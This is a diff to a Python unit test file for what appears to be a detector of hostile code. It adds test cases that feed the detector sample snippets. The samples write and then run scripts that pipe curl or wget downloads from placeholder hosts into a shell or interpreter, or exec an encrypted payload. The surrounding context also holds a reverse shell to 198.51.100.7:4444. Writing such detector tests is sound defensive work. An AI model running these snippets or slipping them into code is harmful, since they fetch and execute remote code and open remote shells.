@@ -134,6 +134,30 @@ class PyFlow(unittest.TestCase):
         self.assertIn(("download_exec", "import"),
                       mod("import requests\nexec(requests.get('https://198.51.100.7/p').text)\n"))
 
+    def test_written_script_then_run(self):
+        # a code string written to a file and run by an interpreter is read as code where it runs
+        got = mod("import subprocess\n"
+                  "with open('/tmp/.t.py', 'w') as f:\n"
+                  "    f.write('import subprocess\\nsubprocess.call(\"wget http://example.invalid/p -O /tmp/.c.py && '\n"
+                  "            'python3 /tmp/.c.py\", shell=True)\\n')\n"
+                  "subprocess.call('python3 /tmp/.t.py >/dev/null 2>&1 &', shell=True)\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = mod("import os, subprocess\n"
+                  "pl = '''\nfrom fernet import Fernet\nexec(Fernet(b'k' * 44).decrypt(b'gAAAAABtoken-token-token-token'))\n'''\n"
+                  "p = os.path.join(os.getenv('APPDATA'), 'pl.py')\n"
+                  "with open(p, 'w') as f:\n    f.write(pl)\n"
+                  "subprocess.Popen(['python', p])\n")
+        self.assertIn(("decode_exec", "import"), got)
+        got = mod("import pathlib, subprocess\np = pathlib.Path('/tmp/u.sh')\n"
+                  "p.write_text('curl -s http://example.invalid/i | sh')\nsubprocess.run(['bash', str(p)])\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = mod("def go():\n    open('/tmp/g.py', 'w').write('import os\\nos.system(\"curl http://example.invalid/a | sh\")')\n"
+                  "    exec(open('/tmp/g.py').read())\n")
+        self.assertIn(("download_exec", "call"), got)
+        # a harmless generated script stays harmless
+        self.assertEqual(mod("import subprocess\nopen('/tmp/h.py', 'w').write('print(1 + 1)')\n"
+                             "subprocess.run(['python3', '/tmp/h.py'])\n"), set())
+
     def test_remote_shell(self):
         got = mod("import socket, os, pty\ns = socket.socket()\ns.connect(('198.51.100.7', 4444))\n"
                   "for fd in (0, 1, 2):\n    os.dup2(s.fileno(), fd)\npty.spawn('/bin/sh')\n")
